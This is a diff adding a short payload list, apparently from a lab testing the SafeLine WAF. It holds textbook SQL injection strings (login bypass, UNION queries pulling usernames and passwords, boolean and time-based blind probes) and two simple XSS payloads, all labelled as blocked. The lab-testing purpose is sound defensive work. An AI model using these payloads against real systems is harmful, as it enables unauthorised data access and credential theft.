@@ -1,0 +1,22 @@
+# SQL Injection Payloads — all blocked by SafeLine WAF in this lab
+# Author: Yash Jadhav
+
+# Basic bypass
+' OR '1'='1
+' OR 1=1--
+admin'--
+
+# UNION-based extraction
+' UNION SELECT username, password FROM users--
+' UNION SELECT table_name,2 FROM information_schema.tables--
+
+# Boolean blind
+1' AND 1=1--
+1' AND (SELECT COUNT(*) FROM users)>0--
+
+# Time-based blind
+1' AND SLEEP(5)--
+
+# XSS (also blocked)
+<script>alert('XSS')</script>
+<img src=x onerror=alert(1)>
